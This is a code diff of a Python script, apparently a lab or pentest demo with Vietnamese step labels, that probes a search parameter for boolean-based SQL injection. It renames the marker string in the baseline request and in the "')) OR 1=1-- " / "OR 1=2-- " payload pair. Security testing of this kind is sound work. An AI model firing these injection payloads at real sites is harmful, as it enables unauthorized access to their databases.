@@ -45,7 +45,7 @@ def main():
     print("Oracle: tham so q co phan chieu ket qua -> chon lam diem tiem")
 
     line("BUOC 2 - YEU CAU NEN (baseline)")
-    base = tools.request(URL, params={"q": "sentinel-no-match"})
+    base = tools.request(URL, params={"q": "truoli-no-match"})
     print("GET " + base["url"])
     print("--> HTTP %d  | so san pham = %s" % (base["status"], count(base)))
 
@@ -57,8 +57,8 @@ def main():
     print("Oracle: khong co error-signature -> chuyen sang kiem chung boolean")
 
     line("BUOC 4 - CAP TRUE/FALSE (boolean-based)")
-    t = tools.request(URL, params={"q": "sentinel-no-match')) OR 1=1-- "})
-    f = tools.request(URL, params={"q": "sentinel-no-match')) OR 1=2-- "})
+    t = tools.request(URL, params={"q": "truoli-no-match')) OR 1=1-- "})
+    f = tools.request(URL, params={"q": "truoli-no-match')) OR 1=2-- "})
     print("true  OR 1=1-- --> HTTP %d  | so san pham = %s" % (t["status"], count(t)))
     print("false OR 1=2-- --> HTTP %d  | so san pham = %s" % (f["status"], count(f)))
 
